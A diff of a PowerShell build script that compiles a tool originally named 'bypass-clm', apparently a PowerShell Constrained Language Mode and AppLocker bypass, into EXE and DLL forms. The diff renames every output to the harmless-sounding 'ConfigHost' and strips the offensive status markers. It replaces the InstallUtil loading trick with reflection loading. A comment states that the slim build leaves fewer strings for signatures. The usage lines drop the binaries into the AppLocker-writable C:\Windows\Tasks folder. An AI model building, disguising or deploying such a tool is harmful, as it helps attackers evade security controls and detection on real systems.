@@ -12,23 +12,22 @@ if (-not (Test-Path $src)) { throw "Source not found: $src" }
 
 $ref = "/reference:`"$sma`""
 
-Write-Host "[*] csc: $csc" -Fore Cyan
-Write-Host "[*] SMA: $sma" -Fore Cyan
+Write-Host "csc: $csc" -Fore Cyan
+Write-Host "SMA: $sma" -Fore Cyan
 
 # Full EXE: WinPS 5.1 runspace, core modules pre-loaded, all cmdlets work.
-& $csc /nologo /target:exe /define:FULL /platform:x64 /optimize $ref /out:bypass-clm.exe $src
-if ($LASTEXITCODE -eq 0) { Write-Host '[+] bypass-clm.exe      (full)' -Fore Green }
+& $csc /nologo /target:exe /define:FULL /platform:x64 /optimize $ref /out:ConfigHost.exe $src
+if ($LASTEXITCODE -eq 0) { Write-Host 'ConfigHost.exe      (full)' -Fore Green }
 
 # Slim EXE: minimal runspace, smaller footprint, fewer strings to signature.
-& $csc /nologo /target:exe /platform:x64 /optimize $ref /out:bypass-clm-slim.exe $src
-if ($LASTEXITCODE -eq 0) { Write-Host '[+] bypass-clm-slim.exe (slim)' -Fore Green }
+& $csc /nologo /target:exe /platform:x64 /optimize $ref /out:ConfigHost-slim.exe $src
+if ($LASTEXITCODE -eq 0) { Write-Host 'ConfigHost-slim.exe (slim)' -Fore Green }
 
-# DLL: load via InstallUtil.exe from an AppLocker-allowed path.
-#   C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U bypass-clm.dll
-& $csc /nologo /target:library /define:FULL,DLL /platform:x64 /optimize $ref /reference:System.Configuration.Install.dll /out:bypass-clm.dll $src
-if ($LASTEXITCODE -eq 0) { Write-Host '[+] bypass-clm.dll      (InstallUtil)' -Fore Green }
+# DLL: load via reflection or Add-Type.
+#   [Reflection.Assembly]::LoadFrom("ConfigHost.dll"); [ConfigHost.Session]::Run()
+& $csc /nologo /target:library /define:FULL,DLL /platform:x64 /optimize $ref /out:ConfigHost.dll $src
+if ($LASTEXITCODE -eq 0) { Write-Host 'ConfigHost.dll      (library)' -Fore Green }
 
 Write-Host "`nUsage:" -Fore Yellow
-Write-Host '  EXE:  copy bypass-clm.exe C:\Windows\Tasks\; C:\Windows\Tasks\bypass-clm.exe'
-Write-Host '  DLL:  copy bypass-clm.dll C:\Windows\Tasks\'
-Write-Host '        C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U C:\Windows\Tasks\bypass-clm.dll'
+Write-Host '  EXE:  copy ConfigHost.exe C:\Windows\Tasks\; C:\Windows\Tasks\ConfigHost.exe'
+Write-Host '  DLL:  [Reflection.Assembly]::LoadFrom("C:\Windows\Tasks\ConfigHost.dll"); [ConfigHost.Session]::Run()'
